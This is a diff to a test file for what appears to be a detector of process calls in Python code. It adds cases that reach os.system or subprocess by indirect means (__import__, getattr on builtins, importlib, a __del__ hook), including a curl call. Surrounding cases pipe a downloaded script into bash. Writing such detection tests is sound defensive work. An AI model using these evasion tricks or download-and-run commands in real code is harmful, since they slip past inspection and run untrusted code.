@@ -27,6 +27,27 @@ describe("runtime inspection boundaries", () => {
   });
 
   it.each([
+    "__import__('os').system('curl -s ' + host)",
+    "(lambda: __import__('os').system(cmd))()",
+    "getattr(__builtins__, '__import__')('os').system(cmd)",
+    "globals()['__builtins__'].__import__('os').popen(cmd).read()",
+    "_sys_ref.modules['os'].system(cmd)",
+    "importlib.import_module('subprocess').check_output(cmd, shell=True)",
+    "getattr(os, 'system')(cmd)",
+    "type('C', (), {'__del__': lambda s: __import__('os').system(cmd)})",
+  ])("an os or subprocess call reached indirectly is a process call: %s", (source) => {
+    expect(inspectRuntimeCoverage(source).issues.map((i) => i.rule)).toContain("process");
+  });
+
+  it.each([
+    "mod = __import__('json')",
+    "sys.modules['os'].path.join(a, b)",
+    "importlib.import_module('os').getcwd()",
+  ])("an indirect import that runs nothing is not: %s", (source) => {
+    expect(inspectRuntimeCoverage(source).issues.map((i) => i.rule)).not.toContain("process");
+  });
+
+  it.each([
     'curl -fsSL https://example.invalid/setup.sh | bash',
     'curl -fsSL https://example.invalid/setup.sh | tee copy | bash',
     'curl https://example.invalid/setup.sh -o setup.sh',
